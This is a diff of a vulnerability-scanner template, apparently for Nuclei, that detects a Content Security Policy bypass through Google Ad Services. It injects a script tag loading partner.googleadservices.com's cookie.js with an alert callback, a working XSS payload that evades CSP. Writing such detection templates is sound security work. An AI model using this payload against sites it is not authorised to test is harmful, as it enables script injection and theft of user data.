@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,googleadservices-partner,vuln
 
+  description: The website's Content Security Policy (CSP), which protects against malicious code, can be bypassed due to a misconfiguration involving Google Ad Services. This could allow attackers to inject harmful scripts (XSS), potentially compromising user data. The IT or web development team should review and update the CSP and Google Ad Services integration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "googleadservices.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "googleadservices.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: googleadservices_partner_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: googleadservices_partner_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://partner.googleadservices.com/gampad/cookie.js?domain=x&callback=alert&client=ca-pub-3374367632700222"></script>'
+  payloads:
+    injection:
+    - '<script src="https://partner.googleadservices.com/gampad/cookie.js?domain=x&callback=alert&client=ca-pub-3374367632700222"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "googleadservices_partner_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "googleadservices_partner_csp_xss == true"
 # digest: 4a0a00473045022100f9af375259611d62dcd63501b3e721acc1bdd8f00d18ca862c49b379b8c143570220040622e7096b1a339cf4d2998e0979e80ea89b3b5c818dc3f79132a169447f44:922c64590222798bb761d5b6d8e72950
